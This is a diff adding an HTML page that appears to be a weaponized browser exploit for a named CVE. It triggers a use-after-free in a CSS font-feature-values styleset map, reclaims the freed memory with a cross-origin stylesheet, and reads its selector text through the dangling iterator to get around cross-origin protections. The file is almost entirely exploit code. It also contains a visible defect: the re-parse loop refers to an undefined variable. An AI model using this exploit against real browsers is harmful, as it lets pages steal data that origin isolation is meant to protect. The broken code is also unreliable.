@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>xorigin</title>
+<style>
+@font-feature-values FV { @styleset { a: 1; b: 2; c: 3; } }
+</style>
+</head><body>
+<img id="hold1" style="display:none" src="https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret.css">
+<img id="hold2" style="display:none" src="https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret2.css">
+<div id="bnr" style="font:700 26px monospace;background:#000;color:#fff;padding:8px;white-space:pre-wrap;min-height:60px">XORIGIN-BOOT</div>
+<pre id="log" style="font:13px monospace;white-space:pre-wrap"></pre>
+<script>
+// CVE-2026-2441 weaponized demo: cross-origin stylesheet content read via UAF.
+// Phase A: dangling iterator on aliases HashMap (lab-verified recipe)
+// Phase B: reclaim with the PARSE allocations of a CROSS-ORIGIN stylesheet
+//          (JS cannot read its rules: sheet.cssRules = SecurityError)
+// Phase C: stale iterator reads - foreign tokens sk<n>_<i> = leaked
+//          cross-origin selector text
+var SECRET_URL = "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret.css";
+var out = { entries: [], leak: [], cssReadable: "unknown", errors: [] };
+function banner(t) { document.getElementById("bnr").textContent = t; }
+function publish() {
+  out.leakedTokens = out.leak.length;
+  out.corsBypass = out.leak.length > 0;
+  document.getElementById("log").textContent = JSON.stringify(out, null, 1);
+  banner("XORIGIN CORSBYPASS=" + out.corsBypass + " TOKENS=" + out.leak.length + " SAMPLE=" + (out.leak[0] || "none"));
+  window.__LAB_RESULT = out;
+}
+function rec(it) {
+  const { value, done } = it.next();
+  if (done) return null;
+  return [String(value[0]), String(value[1])];
+}
+// preload the cross-origin sheet so the later re-parse is a cache hit
+var pre = document.createElement("link");
+pre.rel = "stylesheet";
+pre.href = "https://cdn.statically.io/gh/tomelot-air/gf-exp@main/secret3.css";
+document.head.appendChild(pre);
+function phaseA() {
+  var sheet = null, rule = null;
+  for (const s of document.styleSheets) {
+    let rs; try { rs = s.cssRules; } catch (_) { continue; }
+    for (const r of rs) if (r.constructor.name === "CSSFontFeatureValuesRule") { rule = r; break; }
+  }
+  if (!rule) { banner("XORIGN-NO-RULE"); return; }
+  const map = rule.styleset;
+  const it = map.entries();
+  const e1 = rec(it);
+  if (e1) map.delete(e1[0]);
+  // reallocate: old small bucket buffer freed, iterator dangles
+  for (let i = 0; i < 120; i++) map.set("z" + i.toString(36), i);
+  // phase B: force the cross-origin sheet re-parse NOW (cache hit -> fast)
+  for (const u of SECRET_URLS) {
+    var l = document.createElement("link");
+    l.rel = "stylesheet"; l.href = u;
+    document.head.appendChild(l);
+  }
+  // verify CSSOM really blocks JS from reading it
+  setTimeout(function () {
+    try {
+      var last = document.styleSheets[document.styleSheets.length - 1];
+      var n = last.cssRules.length;
+      out.cssReadable = "yes(" + n + ")";
+    } catch (e) { out.cssReadable = "BLOCKED(" + String(e.name) + ")"; }
+    // phase C: resume the dangling iterator
+    for (let i = 0; i < 12; i++) {
+      let e;
+      try { e = rec(it); } catch (err) { out.errors.push("C" + i + ":" + String(err).slice(0, 60)); break; }
+      if (!e) break;
+      out.entries.push(e[0].slice(0, 24));
+      // foreign tokens from the CROSS-ORIGIN sheet selectors
+      var m = e[0].match(/sk\d+_\d+/g);
+      if (m) out.leak.push(m.join(","));
+    }
+    publish();
+  }, 500);
+}
+pre.addEventListener("load", function () { phaseA(); });
+pre.addEventListener("error", function () { phaseA(); });
+pre.addEventListener("error", function () { banner("XORIGIN-PRELOAD-FAIL"); });
+
+</script></body></html>
